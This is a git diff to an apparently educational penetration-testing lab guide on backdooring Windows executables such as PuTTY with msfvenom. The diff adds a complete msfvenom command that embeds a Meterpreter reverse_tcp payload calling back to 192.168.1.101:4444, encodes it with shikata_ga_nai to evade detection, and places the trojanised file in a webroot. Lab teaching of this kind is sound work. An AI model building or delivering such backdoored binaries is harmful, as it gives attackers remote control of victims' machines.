@@ -269,9 +269,9 @@ exploit
 
 1. Download several legitimate Windows executables you would use regularly (e.g., PuTTY, WinSCP, or apps from PortableApps.com)  
 2. Locate a resource on backdooring EXE files with msfvenom to understand the technique:
-* [Link 1](https://www.offsec.com/metasploit-unleashed/backdooring-exe-files/)
-* [Link 2](https://rapid7.github.io/metasploit-framework/docs/using-metasploit/basics/how-to-use-msfvenom.html)
-* [Link 3](https://www.offsec.com/metasploit-unleashed/msfvenom/)
+* Resource 1: [Metasploit Unleashed: Backdooring EXE Files (OffSec)](https://www.offsec.com/metasploit-unleashed/backdooring-exe-files/)
+* Resource 2: [How to use msfvenom (Rapid7 / Metasploit Framework docs)](https://rapid7.github.io/metasploit-framework/docs/using-metasploit/basics/how-to-use-msfvenom.html)
+* Resource 3: [Metasploit Unleashed: msfvenom (OffSec)](https://www.offsec.com/metasploit-unleashed/msfvenom/)
 3. Use msfvenom to embed a Meterpreter payload into the executable:
 * Change directories to `/var/www` and download the legitimate executable, in this case, the popular PuTTY client:
 * Command via [Link 1](https://www.offsec.com/metasploit-unleashed/backdooring-exe-files/):
@@ -320,7 +320,10 @@ echo -e "search cyber.local\nnameserver 10.0.17.2\nnameserver 8.8.8.8" | sudo te
 <img width="869" height="773" alt="image" src="https://github.com/user-attachments/assets/1fbbea38-51bf-442b-a2a4-67b5ab46d7bb" />
 
 #### Back on track:
-* Next, we use `msfvenom` to inject a `meterpreter` reverse payload into our executable, encode it 3 times using `shikata_ga_nai` and save the backdoored file into our webroot directory
+* Next, we use `msfvenom` to inject a `meterpreter` reverse payload into our executable, encode it 3 times using `shikata_ga_nai` and save the backdoored file into our webroot directory:
+```
+sudo msfvenom -a x86 --platform windows -x putty.exe -k -p windows/meterpreter/reverse_tcp lhost=192.168.1.101 lport=4444 -e x86/shikata_ga_nai -i 3 -b "\x00" -f exe -o puttyX.exe
+```
 
 
 
